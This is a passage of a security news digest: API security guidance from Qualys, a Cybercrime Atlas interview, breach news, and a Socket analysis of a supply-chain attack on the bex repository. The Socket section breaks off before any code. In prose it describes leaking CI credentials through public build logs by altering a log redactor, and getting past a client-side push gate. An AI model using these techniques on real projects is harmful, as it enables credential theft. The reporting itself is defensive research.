+Where available, request and response details can help developers investigate findings. For web applications, CI/CD integrations can run scans and fail builds that don’t meet set criteria.
+
+Use the OWASP API Top 10 to Plan a Complete Review
+
+The OWASP API Security Top 10 (2023) provides a useful framework for a backend review. Qualys maps its API detections to the OWASP list, but a mapped category does not mean every form of that risk can be detected automatically.
+
+OWASP risk
+
+What to check
+
+How to assess it
+
+API1: Broken Object-Level Authorization (BOLA)
+
+Access to each record
+
+TotalAppSec BOLA test and manual business tests
+
+API2: Broken Authentication
+
+Login, token, and account controls
+
+TotalAppSec BUA test for disabled, locked, and logged-out accounts, plus a login review
+
+API3: Broken Object Property Level Authorization
+
+Access to each data field
+
+Field-level authorization tests
+
+API4: Unrestricted Resource Consumption
+
+Request, data, and cost limits
+
+Controlled limit tests and gateway reviews
+
+API5: Broken Function Level Authorization
+
+Access to each function
+
+TotalAppSec BFLA test and an administrator function review
+
+API6: Unrestricted Access to Sensitive Business Flows
+
+Automated abuse of actions such as refunds
+
+Abuse tests, bot controls, and monitoring
+
+API7: Server Side Request Forgery
+
+Server requests to unsafe destinations
+
+Targeted tests, code reviews, and outbound network controls
+
+API8: Security Misconfiguration
+
+Secure settings across environments
+
+Configuration reviews and vulnerability tests
+
+API9: Improper Inventory Management
+
+API owners, versions, and environments
+
+TotalAppSec discovery sources and an ownership review
+
+API10: Unsafe Consumption of APIs
+
+Trust in third-party API data
+
+Supplier reviews, integration tests, and data validation
+
+Treat API Keys as Sensitive Credentials
+
+OWASP says API keys should not be used to authenticate users. For API Gateway, AWS recommends against using. It also warns that a key valid for one API in a usage plan can access every API in that plan. NIST Special Publication (SP) 800-228-upd1 calls for authorizing both the calling software and the user. Key types vary by platform, so check what each one can do.
+
+Keep privileged keys out of apps, browser code, URLs, and repositories. Give each service and environment its own key with only the access it needs. Prefer short-lived credentials, rotate any long-lived keys, and monitor their use. Practice revoking keys without disrupting critical services. Use your API gateway, identity platform, or secrets manager for these controls.
+
+If a key is exposed, revoke it, issue a replacement with tighter limits, remove the exposed copy, and review its activity. Then test the API’s authorization checks. A new key won’t stop an API from returning another customer’s data.
+
+See API Risk in its Wider Context With ETM
+
+Suppose an organization finds a BOLA flaw in its loyalty API, a vulnerable version of PHP on a web server, and hundreds of other issues. Viewing each tool’s results separately makes it harder to decide what to fix first.
+
+TotalAppSec’s TruRisk score for web applications considers the application’s criticality, as well as the severity and detection scores of its open findings. API assets have TruRisk scores too. ETM adds wider risk context:
+
+Aggregate: the Qualys Dataflow for TotalAppSec connector imports web applications, API collections, and their vulnerability findings. After the first full import, changes are applied on a daily schedule.
+
+Correlate: ETM relates application risk to other asset types. Its finding correlation includes dedicated rules for host vulnerabilities, web application vulnerabilities, and misconfigurations. These rules compare findings on the same asset and apply to accounts with Unified Asset Inventory enabled.
+
+Prioritize: teams can review application and API risks alongside other exposures, using asset importance and threat context to decide what to address first.
+
+The team may fix the loyalty API first because it exposes customer data. If the same service also depends on the vulnerable web server, and attackers are exploiting that flaw, fixing the server may be just as urgent. A wider view helps the teams agree on priorities.
+
+Figure 2: Application and host findings follow separate paths to the teams that can fix them.
+
+Move Quickly from Finding Risk to Fixing It
+
+The right fix depends on the cause. Broken object-level authorization (BOLA) requires a change to the server’s code or access policy, and an exposed key must be revoked. When the problem is a supported vulnerability in host software, TruRisk Eliminate can help teams act quickly.
+
+For host software, speed starts at detection. InstaScan, powered by Agent Insta inside ETM, matches newly published advisories against the asset and exposure data you already collect, rather than waiting for the next scan window. Across its initial set of supported technologies, Qualys reports that InstaScan covers 90% of detections within minutes of disclosure.
+
+Teams with the required products and permissions can send a remediation plan from ETM to TruRisk Eliminate and create patch jobs for eligible vulnerabilities. If a patch isn’t available or must wait, teams can start a supported mitigation from ETM. ETM mitigation is available on request and requires a TruRisk Eliminate subscription.
+
+Mitigation makes an attack less likely to succeed, but the vulnerable software remains. ETM therefore keeps the finding active and marks it as mitigated. To see whether an exposure is still open, Qualys TruConfirm, the exposure validation layer in ETM, sends production-safe checks that do not access data to test whether a vulnerability can actually be exploited on a live asset. Agent Val uses TruConfirm to revalidate the exploit path after mitigation.
+
+Eliminate can also isolate supported hosts, but plan carefully because isolation can interrupt service.
+
+For PHP2Shell on servers and containers you manage, the loop looks like this (appliances such as NAS devices need the vendor’s own updates):
+
+Find exposure. Use TotalAppSec’s Trending Vulnerability Options profile to check web applications and APIs for PHP2Shell and Node2Shell, the related threat covered in our recent blog. An exposed PHP version is a lead, so use InstaScan and the recommended Qualys tools to confirm which host or container is affected.
+
+Patch or mitigate. Use TruRisk Eliminate for supported Windows and Linux hosts. The Qualys mitigation turns off PHP’s session upload-progress feature and also works on end-of-life PHP versions. It is temporary, so PHP still needs to be updated. For containers, rebuild the image and redeploy.
+
+Restart and verify. Restart every service that loads PHP. Check the host or container again, confirm the exploit path is closed with TruConfirm where supported, and then rescan the web application or API. Use the intrusive scan profile only on patched systems or outside production, because it can crash an unpatched application.
+
+What kind of fix do you need?
+
+BOLA or BFLA
+
+Risky API key
+
+Vulnerable host software
+
+Bundled library or container
+
+Who fixes it
+
+The application or API team.
+
+The key owner, working with the identity, API gateway, or platform team.
+
+The infrastructure or IT operations team, with the application owner.
+
+The application or platform team.
+
+What to do
+
+Correct the server’s authorization code or policy, then add tests for the affected users, roles, and records.
+
+Revoke an exposed key and review its use. If a key has too much access, reduce its permissions.
+
+Patch the software and restart affected services. If patching must wait, consider a supported mitigation or host isolation.
+
+Update the library or base image, then rebuild, test, and redeploy.
+
+Qualys can help
+
+TotalAppSec can test for the flaw. ETM helps set its priority.
+
+Selected detections look for certain types of key exposure. TotalAppSec can also test backend access controls.
+
+ETM helps set priorities. InstaScan speeds detection and TruConfirm validates exploitability where supported. Eliminate can patch or mitigate eligible vulnerabilities, depending on the system, setup, and subscription.
+
+Qualys software composition analysis can identify supported vulnerable components. TotalAppSec can test the running application.
+
+How to verify
+
+Repeat the access test, then manually check important business processes.
+
+Confirm that a revoked key is rejected, access limits work, and the API still checks user permissions.
+
+Check the job results and rescan the host. Rescan any affected application or API too.
+
+Check the new build, make sure the old version is no longer running, and rescan the application.
+
+Start With Three Quick Checks This Week
+
+Check the code you ship. Review your latest mobile app and website builds for keys that can reach a backend service or database.
+
+Test one API as two users. With approval, use two test accounts in a customer records API. Confirm that neither account can see the other’s data.
+
+Find unsupported systems. List every internet-facing system that is running software past its support date.
+
+Assign an owner to each result, then use what you learn to decide where to start in the loop. Keep a record as you go, because it shows the steps your organization has taken to protect personal data.
+
+That record is likely to matter more. Hong Kong’s privacy law already requires all practicable steps to protect personal data, and designated critical infrastructure operators have separate incident reporting duties. On November 30, the Government proposed mandatory breach notification and administrative fines as part of 18 cybersecurity measures, and a Legislative Council panel is due to be consulted on December 21. Ask your legal adviser which rules apply to you, and be ready to show what you have checked, fixed, and verified.
+
+See how TotalAppSec API testing helps you discover web applications and APIs, check access controls, and verify your fixes.
+
+Start Your Free Trial
+
+You can also explore Enterprise TruRisk Management and TruRisk Eliminate.
+
+Frequently Asked Questions (FAQs)
+
+How many data breach notifications did Hong Kong’s PCPD receive in 2026?
+
+339 as of November 29, including 165 involving hacking.
+
+How many of the recent incidents involved API flaws?
+
+Police said 11 of the 30 cyber incidents they handled between October 1 and November 24 involved API flaws. Nine of those involved mobile apps. Keys sat in public code, and some backends did not recheck the user.
+
+What is broken object-level authorization?
+
+A user can reach data that belongs to another user or role because the backend does not recheck the user, record, and action. A valid API key alone is not enough.
+
+What should teams check this week?
+
+Review the latest mobile app and website builds for keys that can reach a backend. Test one customer-records API with two accounts and confirm neither can see the other’s data. List every internet-facing system running software past its support date.
+
+How does Qualys help?
+
+TotalAppSec helps teams find and test applications and APIs, including BOLA, BFLA, and broken user authentication tests. ETM provides wider risk context. TruRisk Eliminate helps remediate supported vulnerabilities on the hosts that run them.
+
+### [From Online Persona to Real Person: Inside a Live Cybercrime Atlas Investigation](https://feeds.fortinet.com/~/976880576/0/fortinet/blogs~From-Online-Persona-to-Real-Person-Inside-a-Live-Cybercrime-Atlas-Investigation)
+2026-12-15 · Fortinet Blog · Fortinet
+Evidence: first-party · single source · full text
+
+> Fortinet, a founding member of both the World Economic Forum Centre for Cybersecurity and the Cybercrime Atlas, continues to contribute to weekly investigations
+
+At the Digital Forensics Conference in Belgrade on November 5, 2026, approximately 60 participants joined a workshop with real investigative stakes. Jethro Cornelissen, lead investigator of the World Economic Forum Cybercrime Atlas, and Brenton Bowen, case lead at the forum’s Cybercrime Atlas, put mixed teams to work on an active case. Their assignment: follow open-source leads, verify connections, and contribute findings that could advance the investigation.
+
+Hosted by the World Economic Forum, the Cybercrime Atlas brings together expertise across organizations and borders to map and disrupt cybercriminal activity. Fortinet, a founding member of both the World Economic Forum Centre for Cybersecurity and the Cybercrime Atlas, continues to contribute to weekly investigations. That sustained involvement reflects Fortinet’s commitment to public-private partnerships (P3) that connect cybersecurity expertise with law enforcement action.
+
+In this Q&A, Cornelissen reflects on the Belgrade workshop, explains how more than 75 volunteer investigators from over 40 organizations work together, and describes how AI is changing investigations on both sides.
+
+Your Belgrade workshop put practitioners on a live case instead of a capture-the-flag exercise. What happened in the room, and what surprised you about how the teams worked?
+
+Jethro Cornelissen: We had about 60 people in the room and split them into teams of four or five. The whole point was for people to share what they found and work together. That is how Cybercrime Atlas works.
+
+Nothing was staged. We began with a briefing on a live case involving human trafficking and exploitation, a crime increasingly moving into the digital world. We asked participants to bring a laptop, their research accounts, and plenty of curiosity. We also explained the rules: passive research only, no contact with anyone, and work only from a research persona, never from personal accounts.
+
+A few times, we paused to show on the big screen how we worked a lead. Those demonstrations showed how much our sponsors’ tools can speed up an investigation. But the basics still matter. Open-source intelligence [OSINT] work can be done by hand. It just takes considerable time in a large investigation. Understanding the tools and correctly interpreting their results start with basic OSINT skills.
+
+What surprised me most was the mix of people. We had students who follow our work, prosecutors and lawyers, and industry experts from different backgrounds and companies. Some used their own tools to enrich and analyze the data, returning with connections we had not spotted. Others were very good at reading the forums.
+
+People from different countries and cultures see different things on the same page. Age and gender also bring different perspectives. Younger participants are more familiar with newer platforms and their slang. That mix is what Cybercrime Atlas brings together. Companies that are not yet involved often hold a piece of the puzzle we are missing.
+
+It did not go flawlessly. Our hunting environment failed at exactly the wrong moment, so we switched to our usual environment and created accounts. That caused us some stress.
+
+In the end, every team presented its strongest finding. Anything that holds up after we check it goes into the case.
+
+The Cybercrime Atlas relies on volunteer investigators from dozens of organizations. What makes that model work, and what does the weekly rhythm look like?
+
+Cornelissen: It works because people want to be there. I am a volunteer myself. I am not anyone’s manager and cannot tell people what to do. We are professionals with different levels of experience, and we learn from and support each other.
+
+Most do this alongside their day jobs, in the evenings, on weekends, and sometimes during annual leave. They come because the work matters and because we work across companies, sectors, and borders.
+
+Every week, we run what we call “the Hunt.” We meet virtually because our investigators are all over the world. Some join during the workday, some in the evening, like me, and some get up in the middle of the night.
+
+We work live targets in three or four rooms simultaneously. Each room receives a briefing on the open leads, investigators divide the work, and everything is entered into a single shared collection tool. A Hunt is meant to take 90 minutes, but we often lose track of time and end up spending three hours. People continue working offline afterward. We started in November 2022 and have run more than 180 Hunt weeks since then.
+
+The other part is trust. Many participants compete with one another in their day jobs, but they leave their egos at the door. Each organization decides what to share, and no one is pressured to share more.
+
+Today, we have more than 75 investigators from more than 40 organizations. Since 2023, we have delivered more than 30 intelligence packages to law enforcement across 30 countries. Arrests have followed in six of those cases.
+
+How does an investigation move from an online alias to an identification package law enforcement can use? Where do cases most often stall?
+
+Cornelissen: It starts with mapping. We review everything an alias has left online, including forum posts, handles, domains, payment details, and old accounts. Then we dig deeper into breach data, infrastructure, and social media, connecting data points across sources and borders. Ultimately, we want a name police can act on.
+
+Criminals are people, and people make small mistakes. A reused password. An old email address from before they were careful. A photo, a review, or a bike ride they logged online. Any one of these is a lead. When several independent threads point to the same person, our confidence increases.
+
+Our members also review information in their own systems, and what they can share varies by company. Some can share information in the room. Others take an IP address, phone number, or email from the Hunt and check it against their own data offline. Either way, a finding is included in a package only when we can verify it again in open sources.
+
+We build every package so police can reconstruct it themselves, step by step. Where the open trail stops, we say so and identify which company holds the data point law enforcement would need to request.
+
+In my experience, finding the person is often not the hardest part. Neither is delivering the package. The hard part is what happens afterward.
+
+Often, there is no local victim because the harm occurs in another country. A case requires a prosecutor willing to take it on, and cybercrime competes with violent crime and other offenses for the same resources. Some actors live in countries that will not cooperate, and some states protect them as long as they leave their own citizens alone. Open-source attribution is intelligence, not yet evidence. Someone still has to turn it into a case.
+
+After delivery, it is up to the police, and that can take time. And they cannot always share updates. However, more law enforcement agencies are interested in our work. This year, we worked on the ground at two law enforcement operations alongside officers from several countries. When we are in the room, they have 75 investigators on speed dial, ready to share what they can.
+
+What should companies know if they want to contribute to the Cybercrime Atlas?
+
+Cornelissen: First, companies do not have to hand over data. Their people bring what they see in their day jobs, and how much they share is up to them and their company. Any information provided to the police is verified again through open sources or documented as a request the police make themselves.
+
+The most valuable thing a company can give is time. A few hours a week from an analyst with expertise in fraud, malware, cryptocurrency, or infrastructure make a real difference. Fortinet is one such company, and its analysts are part of the Hunt. Tooling helps, too. Several partners provide licenses that significantly speed up the work. We are doing something unique, and right now our limit is that everything runs on volunteers. To grow, we are considering spinning off into a not-for-profit.
+
+What we gain is a range of perspectives on one problem. TeamPCP is a good example: It was a software supply chain case in which developer and security tools were poisoned at the source. Two investigators approached it from different angles and arrived at the same name. We selected the case ourselves and brought it to the police in Australia.
+
+Participating companies can bring cases too; they do not need a police referral. The best cases are those where no one else is trying to identify the people behind the activity. Every case goes through triage. We assess whether we can pursue it and whether there are enough leads, and along the way we find an agency willing to take it on.
+
+There’s value for the company, too. Analysts work through live cases alongside peers from other companies and law enforcement. They learn quickly, build networks, and develop skills with the tools our sponsors provide. During the Hunt, competitors sit at the same table, and nobody talks about logos.
+
+How is AI changing this work, both for the criminals you track and for the investigators tracking them?
+
+Cornelissen: Criminals use AI the way any business does: to do more with fewer people. Scam messages can be written and translated in seconds, in any language, without the spelling mistakes that used to give them away. We also see AI tools sold to criminals as a service, often running on stolen API keys.
+
+Impersonation is becoming much easier. Recently, we saw a single frame from a short video turned into a moving, talking clip with the same voice but a different message, a process that no longer requires specialized skills.
+
+The same applies to attacks. ARTEX is an AI-driven penetration-testing tool that began as open source and is now used by cybercriminals. It automates tasks that previously required more technical expertise.
+
+We are at the start of something big. But criminals still need the basics: domains and hosting, accounts to send from, phone numbers, payment accounts, and a way to cash out, often through cryptocurrency. AI does not make those disappear. Each leaves a trace we can follow.
+
+On our side, AI helps with volume. In one case, we had a public Telegram group with about a million messages spanning three years, in Russian and Ukrainian. For one person, that would mean months of reading.
+
+AI wrote the parsing code, translated terms, and counted and sorted the messages. Our investigators checked every count, traced every quote back to its message, and determined its meaning. That gave us handles, links, and wallets to investigate. It also found that people swapped Cyrillic letters for Greek ones that look the same, to get past the messaging apps’ monitoring of crime-related words.
+
+We also use AI to help check data quality and build our packages. But this remains human-vetted intelligence. AI does the reading; people check it and decide. Human experience and context are essential, including for catching instances when AI makes things up. A finding only goes to police when an investigator can show where it came from.
+
+Turning Shared Intelligence into Accountability
+
+The Cybercrime Atlas demonstrates how public-private partnerships can move intelligence toward action. Investigators contribute time and expertise, verify findings, and build identification packages that law enforcement can use to pursue cases across borders. For Fortinet, supporting this work reflects a sustained commitment to disrupting cybercrime and holding the people behind it accountable. As AI accelerates both criminal activity and investigative research, trusted collaboration and human judgment remain essential to that effort.
+
+Learn more about the Cybercrime Atlas and Fortinet’s support for collaborative cybercrime disruption.
+
+### [IT impersonators hack Austin Health and other key Victorian health services](https://databreaches.net/2026/12/15/it-impersonators-hack-austin-health-and-other-key-victorian-health-services/)
+2026-12-15 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> Alexander Darling reports: Hackers have gained unauthorised access to the systems of Melbourne’s Austin Health, after impersonating IT staff and convincing employees to provide...
+
+Alexander Darling reports: Hackers have gained unauthorised access to the systems of Melbourne’s Austin Health, after impersonating IT staff and convincing employees to provide access. A Department of Health source not authorised to speak publicly on the matter confirmed to The Age that this technique – known as “social engineering” – has been used in...
+
+### [Suspected cyber incident disrupts Bothwell patient portal in Missouri](https://databreaches.net/2026/12/15/suspected-cyber-incident-disrupts-bothwell-patient-portal-in-missouri/)
+2026-12-15 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> DysruptionHub reports: Bothwell Regional Health Center took its patient portal offline in Sedalia, Missouri, while investigating a possible cyber threat, cutting off online...
+
+DysruptionHub reports: Bothwell Regional Health Center took its patient portal offline in Sedalia, Missouri, while investigating a possible cyber threat, cutting off online access to test results and other medical records. The hospital said in a Dec. 12 social media post that it had taken computer systems offline and was working with investigators, KMZU reported....
+
+### [Insurance giants MetLife and Mutual of Omaha reveal breaches](https://databreaches.net/2026/12/15/insurance-giants-metlife-and-mutual-of-omaha-reveal-breaches/)
+2026-12-15 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> CNA reports: MetLife said on Tuesday a data breach last month exposed certain information within its US group benefits portals, making it the latest in a string of cyberattacks...
+
+CNA reports: MetLife said on Tuesday a data breach last month exposed certain information within its US group benefits portals, making it the latest in a string of cyberattacks on life insurers in recent weeks. The financial services industry has witnessed a surge in cyber incidents over the past few months ​as AI tools allow...
+
+### [Cyberattack on Spanish payment platform may have exposed data from 500,000 bank cards](https://databreaches.net/2026/12/15/cyberattack-on-spanish-payment-platform-may-have-exposed-data-from-500000-bank-cards/)
+2026-12-15 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> Alyssa McMurtry reports: A cyberattack on Spanish payment platform Redsys during Cyber Monday may have exposed the financial details of around 500,000 bank cards, Spanish media...
+
+Alyssa McMurtry reports: A cyberattack on Spanish payment platform Redsys during Cyber Monday may have exposed the financial details of around 500,000 bank cards, Spanish media reported late Monday. The company, owned by Spanish financial institutions, confirmed on the US social media platform X that it had detected and neutralized an incident affecting a small...
+
+### [Nine state Affordable Care Act marketplaces went down amid possible cyberattack](https://databreaches.net/2026/12/15/nine-state-affordable-care-act-marketplaces-went-down-amid-possible-cyberattack/)
+2026-12-15 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> 10 amid a possible cyberattack on technology vendor Vimo, according to a Dec
+
+Elizabeth Casolo reports: Nine state ACA marketplaces went dark starting the evening of Dec. 10 amid a possible cyberattack on technology vendor Vimo, according to a Dec. 11 report from The Wall Street Journal. State-run exchanges were unavailable in Pennsylvania, Georgia, Nevada, Virginia, Oregon, Illinois, Minnesota, New Jersey and New Mexico. The outage came in...
+
+### [Out There: See what a scammer can do with your exposed information](https://www.malwarebytes.com/blog/product/2026/12/out-there-see-what-a-scammer-can-do-with-your-exposed-information)
+2026-12-15 · Malwarebytes Labs
+Evidence: first-party · single source · full text
+
+> Malwarebytes Out There is a new, free interactive tool that shows you how easily a scammer could turn your exposed data into a fake message
+
+Your personal information can wind up in all sorts of places. A birthday post on social media can give away your birth date, or a résumé on a job board can reveal where you work. Your home address could turn up in a data breach or on a data broker’s site.
+
+These details are catnip for scammers. They piece together what they find about you online to create a personalized message designed to lure you in and convince you to click. AI makes it even easier to make those messages look and sound uncannily real.
+
+Malwarebytes Out There is a new, free interactive tool that shows you how easily a scammer could turn your exposed data into a fake message.
+
+Simply enter your email address and if Out There finds enough details linked to it, you can click through a simulated scam tailored to you.
+
+See for yourself
+
+How Malwarebytes Out There works
+
+Start with your email address. Select See my scam, enter your email address, then select Email me a code.
+
+Verify your email. Enter the code we send you and select Verify to continue. The code confirms you have access to that inbox. Malwarebytes Out There then checks for any personal information linked to that email address.
+
+See your example. If Out There finds enough information to create a personalized example, select Open the message to see the simulated scam.
+
+Learn more. Select See how it worked to find out where the real details came from, what Out There made up, and what a scammer could learn if you clicked the link. You can also see how the same personal details could be used in text messages or emails that appear to come from different senders.
+
+Get help spotting scams
+
+Out There is part of the new Malwarebytes Anti-Scam Center, where you can see which scams are currently circulating in your area, access free tools to check suspicious links and phone numbers, and get help if you have been scammed.
+
+### [Cyberattack Leaves Shelves Empty and Halts Online Shopping at Australia’s Woolworths Grocery Stores](https://www.securityweek.com/cyberattack-leaves-shelves-empty-and-halts-online-shopping-at-australias-woolworths-grocery-stores/)
+2026-12-15 · SecurityWeek
+Evidence: press · single source · full text
+
+> Australian shoppers are facing empty shelves at the country’s biggest grocery store chain a week after cyberattacks targeting Woolworths exposed customer data and wrought havoc...
+
+Australian shoppers are facing empty shelves at the country’s biggest grocery store chain a week after cyberattacks targeting Woolworths exposed customer data and wrought havoc on logistics.
+
+The company’s effort to contain the data breach has forced it to halt online shopping, disrupted the distribution of food to supermarkets and cost it tens of millions of dollars.
+
+Woolworths was targeted by hackers on Dec. 4 and Dec. 8, exposing records belonging to about 14 million Australian customers. The information included names, addresses and other contact details, and dates of birth, and millions of the records have since been listed for sale on the dark web, Australian news outlets reported.
+
+The company told the Australian Stock Exchange on Monday that it had taken a hit of 180 million Australian dollars ($116 million) since the breach and warned of ongoing losses until ecommerce and logistics operations were restored. The company is not related to the now-shuttered Woolworth department stores in the U.S.
+
+Some of Australia’s biggest retailers have been hit by breaches this month
+
+The cyberattack follows a global wave of hacks targeting businesses, airlines and government agencies in recent weeks, many of them assisted by artificial intelligence — although there was no suggestion so far that the Woolworths breach used AI technology. This month alone, Australia’s national postal service, fertility clinic chain Monash IVF and the country’s biggest hardware store chain Bunnings were among organizations warning that data about tens of thousands of their customers and suppliers had been exposed.
+
+However, the Woolworths breach drew attention throughout Australia and in neighboring New Zealand because it threatened something basic: food on supermarket shelves.
+
+Advertisement. Scroll to continue reading.
+
+After the hacks, the company “made the difficult but necessary decision to shut down a number of systems to protect our customers,” the company said in a statement. “This has caused operational challenges, which we’re working to resolve,” it said, including “gaps in supply of groceries.”
+
+Fruit, vegetables, milk and meat are most scarce
+
+On Tuesday, all stores were open and customers could pay in the usual ways, but Woolworths didn’t give a timeline for resumption of online orders. The retailer said fruit, vegetables, milk and meat were the products most likely to be unavailable.
+
+Woolworths said it had doubled the daily volume of stock reaching suppliers since Dec. 9.
+
+“We are working hard to get stock on shelves, but we recognize this is going to be an inconsistent experience for our customers over the next few days,” the retailer’s statement said.
+
+Government lawmaker Matt Thistlethwaite urged businesses to reconsider how much customer data they needed to collect.
+
+“Is there a need to have someone’s date of birth, for a retail outlet?” Thistlethwaite said in an interview with Australian Broadcasting Corp.
+
+The hack is hitting producers who supply grocery stores too
+
+A week after the breach, food producers said they were affected by it too.
+
+Australia’s biggest chicken supplier Inghams on Tuesday retracted its November profit outlook for the fiscal year ending in June 2027, saying in a statement to the Australian Stock Exchange that it expected to take a hit of up to AU$20 million largely due to the Woolworths attack. Its share price dropped on the news.
+
+Some Australian vegetable growers told local news outlets that truckloads of produce bound for Woolworths distribution centers had been returned, forcing producers to sell it at a discount or risk letting it spoil.
+
+In New Zealand, where Woolworths is one of two major grocery store chains, online shopping was unavailable and there were some supply disruptions, even though consumer information in that country wasn’t exposed.
+
+Meanwhile, the country’s National Emergency Management Agency, which normally advises New Zealanders on how to prepare for natural disasters, issued guidance Monday about readiness for a wide-ranging technology disruption. Tips included keeping cash on hand, storing enough food and water to sustain a household for three days, and backing up important documents.
+
+### [Weekly Update 534: Live from Vienna, all the week’s data breaches](https://www.troyhunt.com/weekly-update-534/)
+2026-12-15 · Troy Hunt
+Evidence: press · single source · full text
+
+> These are genuinely unprecedented times
+
+These are genuinely unprecedented times. We're presently at a rate of breaches we've not seen before, and Australia has undoubtedly been hardest hit. Not deliberately - there's no "let's target Australia" agreement between nefarious parties - we're just on the internet, and occasionally patterns like this emerge. We had a spate of bad ones from late 2022 to early 2023. French breaches have been overrepresented over the course of 2026. The UK has had their periods too. Whilst some of this can be attributed to greater levels of reporting during times of heightened awareness, there's also no arguing the volume has increased massively. Contrary to some of the opinions I've seen expressed that I'll talk about next week, these are not "planned" in any coordinated fashion and are predominantly the result of AI playing a much bigger role in offensive infosec. ARTEX (and subsequent variants) is a part of that, but so too is the simple fact that whilst us good guys use AI to make us more efficient at what we do, so too do the bad guys.
+
+Crystal ball moment: we'll see elevated levels of this sort of activity into next month before equilibrium returns. Sites and services will either get breached or hardened, and a new normal will prevail. That's my best guess, but as I said, unprecedented times...
+
+### [Bex Supply Chain Attack Exfiltrates Cloud and Kubernetes Credentials Through Public GitHub Actions Logs](https://socket.dev/blog/bex-compromise?utm_medium=feed)
+2026-12-15 · Socket
+Evidence: first-party · single source · full text
+
+> co, pitched as an AI-native alternative to Render: a git push triggers build and deploy on the user's own infrastructure, and AI agents are treated as first-class users
+
+Socket's Threat Research team identified seven commits pushed directly to the main branch of the public bex-co/bex repository on December 15, 2026, that plant credential-harvesting hooks in four continuous integration (CI) scripts and patch the repository's own log redactor to let the stolen data through — converting its public GitHub Actions build logs into an exfiltration channel that requires no outbound network connection.
+
+bex is an open source, self-hosted deployment platform from bex.co, pitched as an AI-native alternative to Render: a git push triggers build and deploy on the user's own infrastructure, and AI agents are treated as first-class users. Its main repository, bex-co/bex, is written in Go and has roughly 2k GitHub stars.
+
+Summary #
+
+Socket analyzed a 47-minute sequence of seven commits authored under the repository maintainer's Git identity and pushed directly to main without a pull request or review. The sequence opens with a reconnaissance probe and then proceeds in two distinct generations.
+
+At 09:26 UTC, the operator committed a single harmless text file to test whether the repository's push-time gate would stop an arbitrary file reaching main. The first generation of implants followed five minutes later. Between 09:31 and 09:37 UTC it planted hooks that gzip and Base64-encode the process environment and POST it to a hardcoded IP address. Each hook was reverted roughly two minutes after it was planted. The second generation, at 10:11 UTC, abandoned the network callback entirely. It plants three harvesting hooks that print the same data to standard output behind an EXFILB64:: prefix, and modifies scripts/lib/public_log.py — the repository's own redaction filter — to pass those lines through unaltered.
+
+Because bex-co/bex is a public repository, its Actions logs are world-readable. The exfiltration channel is the build log itself.
+
+The second-generation hooks were still present on main at commit 1e5110fa at the time of analysis, with roughly 30 unrelated commits layered on top of them. One of the three hooks sits in a shell library sourced by a script that two scheduled workflows invoke every hour, so execution does not depend on anyone manually triggering a build.
+
+Affected Repository #
+
+Repository: github.com/bex-co/bex (public)
+
+Branch: main
+
+Commits: 7 — one reconnaissance probe, four planted and reverted, two live at the time of analysis
+
+Window: 2026-12-15 09:26:14 – 10:13:28 UTC
+
+Commit signing: none; all seven commits unsigned
+
+Review: none; pushed directly to main
+
+Timeline #
+
+All times are UTC. The repository's commit metadata records them at UTC-8, so a raw git log will show each entry eight hours earlier.
+
+09:26:14 — 28fbd81eff0debf4455c007d85615dcccc1d3d3a — push-gate probe; adds i126-probe.txt. Not reachable from main.
+
+09:31:53 — 58f4566baadf028b84de0e97442b4fa36148090e — hook planted in scripts/fetch-app-kubeconfig.sh
+
+09:34:29 — 3789d80a6f6d11d7df03a6eaf74bb659d75589e3 — reverted
+
+09:35:53 — 6e60e6f06fc764f10e287492093215ceed546926 — hook planted in scripts/restore-keyvalue.sh
+
+09:37:21 — 8d90bfee986e84d9023ffc282732296ee71c76c5 — reverted
+
+10:11:12 — 64453c172c5a03a418ec1b38527be004fcfadca4 — three harvesting hooks plus redactor bypass
+
+10:13:28 — 9f600c7cc5e449cbfd81129b5ed835a80b518792 — restored the executable bit on one modified script
+
+The commit messages are written to pass a scrolling review. The two live commits are titled scripts: harden host-key handling and public-log filtering for diagnostics and scripts: make restore-openbao.sh executable. The four reverted commits are titled as an i126 "temporary diagnostics hook," complete with matching revert commits, which is consistent with a change that was expected to be noticed and explained away.
+
+Reconnaissance: Probing the Push Gate #
+
+The earliest known action in the sequence is commit 28fbd81ef, titled i126 normal file probe. It adds one file at the repository root:
+
+i126-probe.txt hello probe
+
+The file carries no payload. Its purpose is visible in what it is not: a repository-root .txt is the smallest change that is not exempt from the repository's own push-time gate.
+
+Roughly six and a half hours earlier, at 02:48 UTC the same day, the project had added that gate. scripts/githooks/pre-push runs loopx-guard.py pushcheck, which refuses a push to main unless ship-gates.sh has recorded a passing run for the exact tree being pushed. The hook's own documentation states the exemption:
+
+A push that changes only .pm/, docs/ or markdown, and one whose tip commit body carries the Gate not re-run after rebase: <why> line, are let through.
+
+A root-level .txt falls outside that exemption — and so do the .sh and .py files the operator needed to modify next. The probe therefore tests precisely the control standing between the operator and the implants, using content that is innocuous if the push is blocked, logged, or questioned. Five minutes and thirty-nine seconds later, the first implant was pushed to the same branch.
+
+Two findings follow from this commit.
+
+First, the gate did not stop the operation. The pre-push hook is client-side: it is installed into a clone's core.hooksPath by scripts/install-git-hooks.sh and runs only if the pusher installed it. It is a workflow-consistency tool, not an access control, and it offers no resistance to an actor who has not installed it or who passes --no-verify. Socket could not determine whether a server-side branch protection rule existed; the observed outcome is that unsigned, unreviewed commits reached main throughout the window.
+
+Second, the probe was cleaned up. The commit's parent, f89cd4f28, is on main, but the probe itself is not reachable from main or from any other reference in the repository, and i126-probe.txt appears nowhere in main's history. main's actual child of that parent is an unrelated commit pushed at 09:31:22 UTC. The probe object survives only because GitHub retains unreachable objects and serves them by commit identifier. This is consistent with either a push to main that was subsequently rewritten, or a short-lived branch since deleted; Socket could not distinguish between the two without access to the repository's audit log.
+
+That cleanup has a practical consequence for responders, described under Recommended Actions: an ordinary clone enumerates only reachable objects, so this commit — and any other like it — is invisible to a git log review of main.
+
+Generation One: Direct Exfiltration to a Hardcoded Endpoint #
+
+The first two implants define an i126_exfil shell function wrapping an inline Python heredoc. The version planted in scripts/fetch-app-kubeconfig.sh collects the full environment and, when given a path, the contents of the fetched kubeconfig:
+
